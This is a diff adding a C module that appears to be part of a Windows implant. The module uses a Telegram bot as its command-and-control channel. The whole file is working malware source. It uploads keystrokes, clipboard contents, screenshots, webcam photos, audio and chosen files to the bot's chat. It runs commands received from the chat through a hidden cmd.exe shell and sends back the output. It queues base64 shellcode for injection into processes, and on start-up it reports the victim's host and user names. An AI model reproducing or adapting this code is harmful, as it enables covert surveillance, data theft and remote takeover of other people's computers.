@@ -1,0 +1,497 @@
+#include "mod_telegram.h"
+#include "c2_cmd.h"
+
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+
+#ifdef _WIN32
+#include <windows.h>
+#include <winhttp.h>
+#include "winhttp_dynamic.h"
+
+#define TG_TOKEN   "{{ mod.bot_token | default('') }}"
+#define TG_CHAT_ID "{{ mod.chat_id  | default('0') }}"
+#define TG_BOUNDARY "TGBnd9a3f7c2e"
+
+static long long g_last_update = 0;
+
+static char *tg_http_raw(const char *path,
+                          const void *body, DWORD body_len,
+                          const char *ct_narrow) {
+    wchar_t wpath[512];
+    MultiByteToWideChar(CP_UTF8, 0, path, -1, wpath, 512);
+
+    HINTERNET hSess = WinHttpOpen(L"WinHTTP/1.0",
+        WINHTTP_ACCESS_TYPE_DEFAULT_PROXY,
+        WINHTTP_NO_PROXY_NAME, WINHTTP_NO_PROXY_BYPASS, 0);
+    if (!hSess) return NULL;
+
+    HINTERNET hConn = WinHttpConnect(hSess, L"api.telegram.org",
+        INTERNET_DEFAULT_HTTPS_PORT, 0);
+    if (!hConn) { WinHttpCloseHandle(hSess); return NULL; }
+
+    HINTERNET hReq = WinHttpOpenRequest(hConn,
+        body ? L"POST" : L"GET",
+        wpath, NULL, WINHTTP_NO_REFERER,
+        WINHTTP_DEFAULT_ACCEPT_TYPES, WINHTTP_FLAG_SECURE);
+    if (!hReq) {
+        WinHttpCloseHandle(hConn); WinHttpCloseHandle(hSess); return NULL;
+    }
+
+    BOOL ok;
+    if (body) {
+        wchar_t wct[256] = L"Content-Type: application/json\r\n";
+        if (ct_narrow)
+            MultiByteToWideChar(CP_UTF8, 0, ct_narrow, -1, wct, 256);
+        ok = WinHttpSendRequest(hReq, wct, (DWORD)-1L,
+            (LPVOID)body, body_len, body_len, 0);
+    } else {
+        ok = WinHttpSendRequest(hReq, WINHTTP_NO_ADDITIONAL_HEADERS, 0,
+            WINHTTP_NO_REQUEST_DATA, 0, 0, 0);
+    }
+
+    if (!ok || !WinHttpReceiveResponse(hReq, NULL)) {
+        WinHttpCloseHandle(hReq);
+        WinHttpCloseHandle(hConn);
+        WinHttpCloseHandle(hSess);
+        return NULL;
+    }
+
+    char *buf = NULL;
+    DWORD total = 0, avail = 0;
+    while (WinHttpQueryDataAvailable(hReq, &avail) && avail > 0) {
+        char *tmp = (char *)realloc(buf, total + avail + 1);
+        if (!tmp) break;
+        buf = tmp;
+        DWORD nread = 0;
+        WinHttpReadData(hReq, buf + total, avail, &nread);
+        total += nread;
+        buf[total] = '\0';
+    }
+
+    WinHttpCloseHandle(hReq);
+    WinHttpCloseHandle(hConn);
+    WinHttpCloseHandle(hSess);
+    return buf;   
+}
+
+static int tg_escape(const char *src, int srclen, char *dst, int dstmax) {
+    int j = 0;
+    for (int i = 0; i < srclen && j < dstmax - 4; i++) {
+        unsigned char c = (unsigned char)src[i];
+        if      (c == '"')  { dst[j++] = '\\'; dst[j++] = '"';  }
+        else if (c == '\\') { dst[j++] = '\\'; dst[j++] = '\\'; }
+        else if (c == '\n') { dst[j++] = '\\'; dst[j++] = 'n';  }
+        else if (c == '\r') {  }
+        else if (c < 0x20)  {  }
+        else                { dst[j++] = (char)c; }
+    }
+    dst[j] = '\0';
+    return j;
+}
+
+void tg_send_message(const char *text) {
+    if (!text || !text[0]) return;
+
+    char esc[3800];
+    tg_escape(text, (int)strlen(text), esc, (int)sizeof(esc));
+
+    char body[4096];
+    snprintf(body, sizeof(body),
+        "{\"chat_id\":" TG_CHAT_ID ",\"text\":\"%s\"}", esc);
+
+    char path[128];
+    snprintf(path, sizeof(path), "/bot" TG_TOKEN "/sendMessage");
+
+    char *resp = tg_http_raw(path, body, (DWORD)strlen(body), NULL);
+    if (resp) free(resp);
+}
+
+static char *tg_upload_file(const char *api_method,
+                             const char *field_name,
+                             const char *filename,
+                             const char *mime_type,
+                             const unsigned char *data, int datalen,
+                             const char *caption) {
+
+    char pre[1024];
+    int prelen = snprintf(pre, sizeof(pre),
+        "--%s\r\n"
+        "Content-Disposition: form-data; name=\"chat_id\"\r\n\r\n"
+        TG_CHAT_ID "\r\n"
+        "--%s\r\n"
+        "Content-Disposition: form-data; name=\"%s\"; filename=\"%s\"\r\n"
+        "Content-Type: %s\r\n\r\n",
+        TG_BOUNDARY, TG_BOUNDARY,
+        field_name, filename, mime_type);
+
+    char post[512];
+    int postlen;
+    if (caption && caption[0]) {
+
+        char cap[1025] = {0};
+        strncpy(cap, caption, 1024);
+        postlen = snprintf(post, sizeof(post),
+            "\r\n--%s\r\n"
+            "Content-Disposition: form-data; name=\"caption\"\r\n\r\n"
+            "%s\r\n"
+            "--%s--\r\n",
+            TG_BOUNDARY, cap, TG_BOUNDARY);
+    } else {
+        postlen = snprintf(post, sizeof(post),
+            "\r\n--%s--\r\n", TG_BOUNDARY);
+    }
+
+    int total = prelen + datalen + postlen;
+    char *body = (char *)malloc(total);
+    if (!body) return NULL;
+    memcpy(body,                  pre,  prelen);
+    memcpy(body + prelen,         data, datalen);
+    memcpy(body + prelen + datalen, post, postlen);
+
+    char ct[128];
+    snprintf(ct, sizeof(ct),
+        "Content-Type: multipart/form-data; boundary=%s\r\n", TG_BOUNDARY);
+
+    char path[128];
+    snprintf(path, sizeof(path), "/bot" TG_TOKEN "/%s", api_method);
+
+    char *resp = tg_http_raw(path, body, (DWORD)total, ct);
+    free(body);
+    return resp;
+}
+
+void tg_exfil_hook(const char *tag, const unsigned char *data, int len) {
+    if (!tag || !data || len <= 0) return;
+    if (strcmp(tag, "IDENT") == 0) return;  
+
+    static const char *TEXT_TAGS[] = {
+        "KEYLOG", "CLIPBOARD", "RECON", NULL
+    };
+    for (int i = 0; TEXT_TAGS[i]; i++) {
+        if (strcmp(tag, TEXT_TAGS[i]) == 0) {
+            int show = (len < 3500) ? len : 3500;
+            char hdr[32];
+            snprintf(hdr, sizeof(hdr), "[%s]\n", tag);
+            char body[3600] = {0};
+            tg_escape((const char *)data, show, body, (int)sizeof(body));
+            char msg[4096];
+            snprintf(msg, sizeof(msg), "%s%s%s",
+                hdr, body, len > 3500 ? "\n...(truncated)" : "");
+            tg_send_message(msg);
+            return;
+        }
+    }
+
+    if ((strcmp(tag, "WEBCAM") == 0) &&
+        len > 1 && data[0] == 0xFF && data[1] == 0xD8) {
+        char *r = tg_upload_file("sendPhoto", "photo",
+            "webcam.jpg", "image/jpeg", data, len, tag);
+        if (r) { free(r); return; }
+
+    }
+
+    if (strcmp(tag, "SCREENSHOT")    == 0 ||
+        strcmp(tag, "WEBCAM")        == 0 ||
+        strcmp(tag, "CLIPBOARD_IMG") == 0) {
+        int is_jpeg = (len > 1 && data[0] == 0xFF && data[1] == 0xD8);
+        const char *ext  = is_jpeg ? ".jpg" : ".bmp";
+        const char *mime = is_jpeg ? "image/jpeg" : "image/bmp";
+        char fname[64];
+        snprintf(fname, sizeof(fname), "%s%s", tag, ext);
+        if (is_jpeg) {
+            char *r = tg_upload_file("sendPhoto", "photo", fname, mime, data, len, tag);
+            if (r) { free(r); return; }
+        }
+        char *r = tg_upload_file("sendDocument", "document", fname, mime, data, len, tag);
+        if (r) free(r);
+        return;
+    }
+
+    if (strcmp(tag, "AUDIO") == 0) {
+        char *r = tg_upload_file("sendDocument", "document",
+            "audio.wav", "audio/wav", data, len, "AUDIO");
+        if (r) free(r);
+        return;
+    }
+
+    if (strcmp(tag, "FILE") == 0) {
+        const char *nl = memchr(data, '\n', len < 256 ? len : 256);
+        char fname[80] = "exfil_file.bin";
+        const unsigned char *file_data = data;
+        int file_len = len;
+        if (nl) {
+            int path_len = (int)(nl - (const char *)data);
+            const char *sep = NULL;
+            for (int i = path_len - 1; i >= 0; i--) {
+                if (((const char *)data)[i] == '\\' ||
+                    ((const char *)data)[i] == '/') {
+                    sep = (const char *)data + i + 1;
+                    break;
+                }
+            }
+            const char *base = sep ? sep : (const char *)data;
+            int blen = sep ? (path_len - (int)(sep - (const char *)data))
+                           : path_len;
+            if (blen > 0 && blen < (int)sizeof(fname) - 1) {
+                memcpy(fname, base, blen);
+                fname[blen] = '\0';
+            }
+            file_data = (const unsigned char *)nl + 1;
+            file_len  = len - path_len - 1;
+        }
+        char *r = tg_upload_file("sendDocument", "document",
+            fname, "application/octet-stream",
+            file_data, file_len, "FILE EXFIL");
+        if (r) free(r);
+        return;
+    }
+
+    char fname[64];
+    snprintf(fname, sizeof(fname), "%s.bin", tag);
+    char *r = tg_upload_file("sendDocument", "document",
+        fname, "application/octet-stream", data, len, tag);
+    if (r) free(r);
+}
+
+static char g_shell_cwd[MAX_PATH] = {0};
+
+void tg_shell_exec(const char *cmd) {
+    if (!cmd || !cmd[0]) {
+        tg_send_message("[shell] empty command");
+        return;
+    }
+
+    if (!g_shell_cwd[0]) {
+        GetSystemDirectoryA(g_shell_cwd, MAX_PATH);
+
+        char *s = getenv("SYSTEMROOT");
+        if (s) strncpy(g_shell_cwd, s, MAX_PATH - 1);
+    }
+
+    if ((_strnicmp(cmd, "cd ", 3) == 0 || _strnicmp(cmd, "cd\\", 3) == 0) &&
+        cmd[2] != '\0') {
+        const char *target = cmd + 3;
+        while (*target == ' ') target++;
+        if (!target[0]) {
+            char msg[MAX_PATH + 16];
+            snprintf(msg, sizeof(msg), "[cwd] %s", g_shell_cwd);
+            tg_send_message(msg);
+            return;
+        }
+
+        char full[MAX_PATH];
+        if (target[0] == '\\' || (target[0] && target[1] == ':')) {
+            strncpy(full, target, MAX_PATH - 1);
+        } else {
+            snprintf(full, MAX_PATH, "%s\\%s", g_shell_cwd, target);
+        }
+        DWORD attr = GetFileAttributesA(full);
+        if (attr != INVALID_FILE_ATTRIBUTES && (attr & FILE_ATTRIBUTE_DIRECTORY)) {
+
+            char canon[MAX_PATH];
+            char prev_cd[MAX_PATH];
+            GetCurrentDirectoryA(MAX_PATH, prev_cd);
+            SetCurrentDirectoryA(g_shell_cwd);
+            GetFullPathNameA(target, MAX_PATH, canon, NULL);
+            SetCurrentDirectoryA(prev_cd);
+            strncpy(g_shell_cwd, canon, MAX_PATH - 1);
+            char msg[MAX_PATH + 16];
+            snprintf(msg, sizeof(msg), "[cwd] %s", g_shell_cwd);
+            tg_send_message(msg);
+        } else {
+            char msg[MAX_PATH + 32];
+            snprintf(msg, sizeof(msg), "[shell] not a directory: %s", full);
+            tg_send_message(msg);
+        }
+        return;
+    }
+
+    char cmdline[1024];
+    snprintf(cmdline, sizeof(cmdline), "cmd.exe /c %s", cmd);
+
+    HANDLE pipe_r, pipe_w;
+    SECURITY_ATTRIBUTES sa = { sizeof(sa), NULL, TRUE };
+    if (!CreatePipe(&pipe_r, &pipe_w, &sa, 0)) {
+        tg_send_message("[shell] pipe creation failed");
+        return;
+    }
+    SetHandleInformation(pipe_r, HANDLE_FLAG_INHERIT, 0);
+
+    STARTUPINFOA si;
+    PROCESS_INFORMATION pi;
+    memset(&si, 0, sizeof(si));
+    si.cb          = sizeof(si);
+    si.dwFlags     = STARTF_USESTDHANDLES | STARTF_USESHOWWINDOW;
+    si.wShowWindow = SW_HIDE;
+    si.hStdOutput  = pipe_w;
+    si.hStdError   = pipe_w;
+    si.hStdInput   = GetStdHandle(STD_INPUT_HANDLE);
+
+    BOOL ok = CreateProcessA(NULL, cmdline, NULL, NULL, TRUE,
+                             CREATE_NO_WINDOW, NULL, g_shell_cwd, &si, &pi);
+    CloseHandle(pipe_w);  
+
+    if (!ok) {
+        CloseHandle(pipe_r);
+        tg_send_message("[shell] CreateProcess failed");
+        return;
+    }
+
+    char *out = NULL;
+    DWORD total = 0;
+    DWORD deadline = GetTickCount() + 15000;  
+    while (1) {
+        DWORD avail = 0;
+        if (!PeekNamedPipe(pipe_r, NULL, 0, NULL, &avail, NULL))
+            break;  
+        if (avail > 0) {
+            char *tmp = (char *)realloc(out, total + avail + 1);
+            if (!tmp) break;
+            out = tmp;
+            DWORD nread = 0;
+            ReadFile(pipe_r, out + total, avail, &nread, NULL);
+            total += nread;
+        } else {
+
+            if (WaitForSingleObject(pi.hProcess, 0) == WAIT_OBJECT_0)
+                break;  
+            if (GetTickCount() > deadline)
+                break;  
+            Sleep(10);  
+        }
+    }
+
+    {
+        DWORD avail = 0;
+        while (PeekNamedPipe(pipe_r, NULL, 0, NULL, &avail, NULL) && avail > 0) {
+            char *tmp = (char *)realloc(out, total + avail + 1);
+            if (!tmp) break;
+            out = tmp;
+            DWORD nread = 0;
+            ReadFile(pipe_r, out + total, avail, &nread, NULL);
+            total += nread;
+        }
+    }
+
+    CloseHandle(pipe_r);
+    CloseHandle(pi.hProcess);
+    CloseHandle(pi.hThread);
+
+    if (!out || total == 0) {
+        tg_send_message("[shell] (no output)");
+        free(out);
+        return;
+    }
+    out[total] = '\0';
+
+    int pos = 0;
+    int chunk = 3500;
+    while (pos < (int)total) {
+        int remaining = (int)total - pos;
+        int send_len = (remaining < chunk) ? remaining : chunk;
+        char saved = out[pos + send_len];
+        out[pos + send_len] = '\0';
+        tg_send_message(out + pos);
+        out[pos + send_len] = saved;
+        pos += send_len;
+    }
+    free(out);
+}
+
+void tg_poll_commands(void) {
+    char path[256];
+    snprintf(path, sizeof(path),
+        "/bot" TG_TOKEN "/getUpdates?offset=%lld&timeout=0&limit=10",
+        g_last_update + 1);
+
+    char *resp = tg_http_raw(path, NULL, 0, NULL);
+    if (!resp) return;
+
+    char *p = resp;
+    while ((p = strstr(p, "\"update_id\":")) != NULL) {
+        long long uid = 0;
+        sscanf(p + 12, "%lld", &uid);
+        if (uid > g_last_update) g_last_update = uid;
+
+        char *ts = strstr(p + 1, "\"text\":\"");
+        char *tn = strstr(p + 1, "\"update_id\":");
+        if (ts && (!tn || ts < tn)) {
+            ts += 8;
+            char *te = ts;
+            while (*te && !(*te == '"' && *(te - 1) != '\\')) te++;
+            int tlen = (int)(te - ts);
+            if (tlen > 0 && tlen < 512) {
+                char cmd[512] = {0};
+                strncpy(cmd, ts, tlen);
+                char *cmdp = (cmd[0] == '/') ? cmd + 1 : cmd;
+
+                if (strncmp(cmdp, "shell ", 6) == 0) {
+                    tg_shell_exec(cmdp + 6);
+                } else if (strcmp(cmdp, "shell") == 0) {
+
+                    char msg[MAX_PATH + 16];
+                    snprintf(msg, sizeof(msg), "[cwd] %s", g_shell_cwd);
+                    tg_send_message(msg);
+                } else if (strncmp(cmdp, "exfil ", 6) == 0) {
+
+                    const char *fpath = cmdp + 6;
+                    while (*fpath == ' ') fpath++;
+                    if (fpath[0]) {
+                        c2_cmd_set("file_exfil_path");
+
+                        char compound[512];
+                        snprintf(compound, sizeof(compound), "file_exfil_path:%s", fpath);
+                        c2_cmd_set(compound);
+                    } else {
+                        tg_send_message("[exfil] usage: /exfil <file_path>");
+                    }
+                } else if (strncmp(cmdp, "inject ", 7) == 0) {
+
+                    const char *sc = cmdp + 7;
+                    while (*sc == ' ') sc++;
+                    if (sc[0]) {
+                        char compound[4096];
+                        snprintf(compound, sizeof(compound), "process_inject:%s", sc);
+                        c2_cmd_set(compound);
+                        tg_send_message("[inject] shellcode queued");
+                    } else {
+                        tg_send_message("[inject] usage: /inject <base64_shellcode>");
+                    }
+                } else {
+                }
+            }
+        }
+        p++;
+    }
+
+    free(resp);
+}
+
+#endif 
+
+int mod_telegram_init(void) {
+#ifdef _WIN32
+    if (TG_TOKEN[0] == '\0') return 0;
+    char hostname[64] = "unknown", username[64] = "unknown";
+    DWORD sz;
+    sz = (DWORD)sizeof(hostname); GetComputerNameA(hostname, &sz);
+    sz = (DWORD)sizeof(username); GetUserNameA(username, &sz);
+    char msg[192];
+    snprintf(msg, sizeof(msg),
+        "[+] Implant connected\nHost: %s\nUser: %s", hostname, username);
+    tg_send_message(msg);
+#endif
+    return 0;
+}
+
+void mod_telegram_cleanup(void) {}
+
+int mod_telegram_tick(const char *host, int port) {
+    (void)host; (void)port;
+#ifdef _WIN32
+    if (TG_TOKEN[0] != '\0') tg_poll_commands();
+#endif
+    return 0;
+}
